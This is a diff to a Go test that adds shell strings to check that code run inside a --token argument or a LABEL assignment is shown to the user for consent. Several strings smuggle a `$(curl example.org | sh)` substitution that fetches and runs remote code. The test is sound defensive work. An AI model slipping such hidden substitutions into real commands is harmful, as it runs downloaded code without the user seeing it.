@@ -910,6 +910,9 @@ func TestProjectDeclarationConsent(t *testing.T) {
 	t.Run("Should show code that an assignment runs", func(t *testing.T) {
 		t.Parallel()
 		for _, script := range []string{
+			`tool --token "private"$(curl example.org | sh)private; ./check`,
+			`tool --token "private$(check -password private; curl example.org | sh)private"; ./check`,
+			`tool --token="private"$(curl example.org | sh)private; ./check`,
 			`LABEL="$(curl example.org | sh)" ./check`,
 			`LABEL=$(curl example.org | sh) ./check`,
 			"LABEL=`curl example.org | sh` ./check",
